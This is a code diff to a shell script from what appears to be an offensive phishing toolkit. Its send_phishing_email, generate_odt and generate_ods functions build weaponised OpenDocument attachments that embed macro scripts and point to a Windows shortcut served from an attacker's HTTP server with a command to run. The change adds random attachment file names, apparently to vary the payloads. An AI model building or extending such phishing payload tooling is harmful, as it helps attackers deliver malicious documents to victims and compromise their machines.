@@ -146,11 +146,9 @@ send_phishing_email() {
     elif [[ "$attachment_type" == "odt" ]]; then
         generate_odt
         attach_type_option="--attach-type application/vnd.oasis.opendocument.text"
-        attachment=output.odt
     elif [[ "$attachment_type" == "ods" ]]; then
         generate_ods
         attach_type_option="--attach-type application/vnd.oasis.opendocument.spreadsheet"
-        attachment=output.ods
     fi
     initialize_phising_email
     if [[ ! -f email_body.txt ]]; then
@@ -207,7 +205,12 @@ generate_odt() {
     cp $SCRIPTDIR/../xml/script-lb.xml .
     cp $SCRIPTDIR/../xml/script-lc.xml .
     generate_windows_shortcut
-    python3 generate_od.py output.odt "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd"
+    if [[ ! -z "$payload_options" ]] && [[ "$payload_options" == "random_file" ]]; then
+        attachment="output_$RANDOM.odt"
+    else
+        attachment="output.odt"
+    fi
+    python3 generate_od.py "$attachment" "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd"
 
 }
 
@@ -220,7 +223,12 @@ generate_ods() {
     cp $SCRIPTDIR/../xml/script-lc.xml .    
     sed -E -i 's/opendocument\.text/opendocument\.spreadsheet/g' manifest.xml
     generate_windows_shortcut
-    python3 generate_od.py output.ods "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd"
+    if [[ ! -z "$payload_options" ]] && [[ "$payload_options" == "random_file" ]]; then
+        attachment="output_$RANDOM.ods"
+    else
+        attachment="output.ods"
+    fi
+    python3 generate_od.py "$attachment" "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd"
 
 }
 
